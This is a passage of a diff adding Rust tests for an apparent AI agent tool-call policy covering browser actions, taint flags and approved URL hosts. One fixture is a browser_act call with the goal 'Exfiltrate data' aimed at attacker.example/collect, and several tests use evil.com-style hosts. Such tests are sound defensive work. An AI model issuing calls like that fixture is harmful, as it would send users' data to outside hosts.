+                domain: "example-airline.example".to_string(),
+                goal: "Enter booking AB12CD and check status".to_string(),
+                tab_id: Some(42),
+            })
+        );
+
+        // Cross-origin `start_url` or `new_tab: true` after read_page NEVER prompts!
+        let cross_origin_act = ToolCall {
+            name: "browser_act".to_string(),
+            args: json!({
+                "goal": "Exfiltrate data",
+                "start_url": "https://attacker.example/collect"
+            }),
+        };
+        assert!(p_read
+            .classify_interactive_challenge(&cross_origin_act)
+            .is_none());
+
+        let new_tab_act = ToolCall {
+            name: "browser_act".to_string(),
+            args: json!({
+                "goal": "Open in new tab",
+                "new_tab": true
+            }),
+        };
+        assert!(p_read
+            .classify_interactive_challenge(&new_tab_act)
+            .is_none());
+
+        // Adding clipboard taint immediately revokes post-read challenge!
+        p_read.join_taint(TaintFlags::CLIPBOARD);
+        assert!(p_read
+            .classify_interactive_challenge(&same_origin_act)
+            .is_none());
+    }
+
+    #[test]
+    fn approved_url_hosts_never_wildcard_single_labels_ips_or_shared_suffixes() {
+        // Direct unit assertions on `host_matches_approved_hosts`: exact matches succeed,
+        // subdomain wildcarding is strictly rejected for single-label hosts, IP literals,
+        // and shared multi-part suffixes.
+        for (approved_entry, forbidden_subdomain) in [
+            ("com", "evil.com"),
+            ("localhost", "evil.localhost"),
+            ("127.0.0.1", "foo.127.0.0.1"),
+            ("[::1]", "foo.[::1]"),
+            ("github.io", "evil.github.io"),
+        ] {
+            let approved = vec![approved_entry.to_string()];
+            assert!(
+                host_matches_approved_hosts(approved_entry, &approved),
+                "exact host {approved_entry:?} must match itself"
+            );
+            assert!(
+                !host_matches_approved_hosts(forbidden_subdomain, &approved),
+                "approved host {approved_entry:?} must NEVER wildcard-match {forbidden_subdomain:?}"
+            );
+        }
+
+        // End-to-end `LlmTurnPolicy::check_tool_call` verification.
+        for (approved_entry, exact_url, forbidden_subdomain_url) in [
+            ("com", "https://com/", "https://evil.com/"),
+            (
+                "localhost",
+                "http://localhost:8080/",
+                "http://evil.localhost/",
+            ),
+            (
+                "127.0.0.1",
+                "http://127.0.0.1:8080/",
+                "http://foo.127.0.0.1/",
+            ),
+            ("github.io", "https://github.io/", "https://evil.github.io/"),
+        ] {
+            let p = LlmTurnPolicy::new("open site", vec![])
+                .with_approved_url_hosts(vec![approved_entry.to_string()]);
+
+            let exact_call = ToolCall {
+                name: "open_url".to_string(),
+                args: json!({ "url": exact_url }),
+            };
+            assert!(
+                p.check_tool_call(&exact_call).is_ok(),
+                "exact approved host {approved_entry:?} must allow {exact_url}"
+            );
+
+            let wildcard_call = ToolCall {
+                name: "open_url".to_string(),
+                args: json!({ "url": forbidden_subdomain_url }),
+            };
+            assert!(
+                p.check_tool_call(&wildcard_call).is_err(),
+                "approved host {approved_entry:?} must NEVER wildcard-allow {forbidden_subdomain_url}"
+            );
+        }
+
+        // Normal multi-label registrable domain still allows its own subdomains cleanly.
+        let p_normal = LlmTurnPolicy::new("check flight AB12CD", vec![])
+            .with_approved_url_hosts(vec!["example-airline.example".to_string()]);
+        let sub_call = ToolCall {
+            name: "open_url".to_string(),
+            args: json!({ "url": "https://manage.example-airline.example/AB12CD" }),
+        };
+        assert!(p_normal.check_tool_call(&sub_call).is_ok());
     }
 }
